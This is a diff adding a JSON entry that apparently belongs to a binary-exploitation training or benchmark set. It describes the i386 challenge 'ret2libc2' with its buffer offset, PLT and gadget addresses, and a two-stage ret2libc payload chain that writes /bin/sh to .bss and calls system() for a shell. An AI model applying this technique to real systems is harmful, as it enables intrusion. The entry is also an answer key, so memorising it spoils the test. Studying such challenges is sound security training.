@@ -1,0 +1,19 @@
+{
+  "binary": "ret2libc2",
+  "architecture": "i386",
+  "vulnerability_type": "ret2libc_stage2",
+  "description": "system known, /bin/sh NOT in binary - need to write it",
+  "offset": 112,
+  "key_addresses": {
+    "system_plt": "0x08048490",
+    "gets_plt": "0x08048460",
+    "bss_addr": "0x0804a080",
+    "pop_ret": "0x0804843d"
+  },
+  "exploit_strategy": {
+    "type": "ret2libc_2stage",
+    "description": "Use gets() to write /bin/sh to bss, then call system(bss)",
+    "payload": "padding + gets_plt + pop_ret + bss + system_plt + fake_ret + bss"
+  },
+  "difficulty": "intermediate"
+}
